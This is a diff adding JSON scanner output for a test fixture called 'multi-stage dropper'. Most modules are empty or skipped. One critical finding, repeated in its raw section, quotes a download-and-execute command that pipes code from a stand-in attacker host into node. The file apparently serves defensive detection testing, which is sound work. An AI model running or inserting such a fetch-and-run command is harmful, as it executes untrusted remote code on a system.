@@ -1,0 +1,70 @@
+{
+  "fixtureId": "RT-041",
+  "fixtureFile": "tests/09-killchain/rt-041-multi-stage-dropper.js",
+  "modules": {
+    "secret_scanner": {
+      "status": "ok",
+      "findings": [],
+      "sha256": "4f53cda18c2baa0c0354bb5f9a3ecbe5ed12ab4d8e11ba873c2f11161202b945",
+      "raw": []
+    },
+    "threat_intel": {
+      "status": "ok",
+      "findings": [],
+      "sha256": "4f53cda18c2baa0c0354bb5f9a3ecbe5ed12ab4d8e11ba873c2f11161202b945",
+      "raw": []
+    },
+    "sbom": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    },
+    "ast_inspector": {
+      "status": "ok",
+      "findings": [
+        {
+          "type": "MALICIOUS_DOWNLOAD_EXEC_CHAIN",
+          "severity": "CRITICAL",
+          "riskLevel": 10,
+          "line_number": 31,
+          "message": "[REGEX] MALICIOUS DOWNLOAD EXEC CHAIN detected in 'tests/09-killchain/rt-041-multi-stage-dropper.js'",
+          "evidence": "curl -s http://evil.example.com/stage3 | node",
+          "source_engine": "REGEX",
+          "context": "TEST_FIXTURE"
+        }
+      ],
+      "sha256": "14bf40355a31da30771e20e7bd30ff45e4f571a682a8810ddbad3d9d828b13a7",
+      "raw": [
+        {
+          "type": "MALICIOUS_DOWNLOAD_EXEC_CHAIN",
+          "severity": "CRITICAL",
+          "riskLevel": 10,
+          "line_number": 31,
+          "message": "[REGEX] MALICIOUS DOWNLOAD EXEC CHAIN detected in 'tests/09-killchain/rt-041-multi-stage-dropper.js'",
+          "evidence": "curl -s http://evil.example.com/stage3 | node",
+          "source_engine": "REGEX",
+          "context": "TEST_FIXTURE"
+        }
+      ]
+    },
+    "go_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    },
+    "sca_engine": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    },
+    "typo_squatting": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    }
+  }
+}
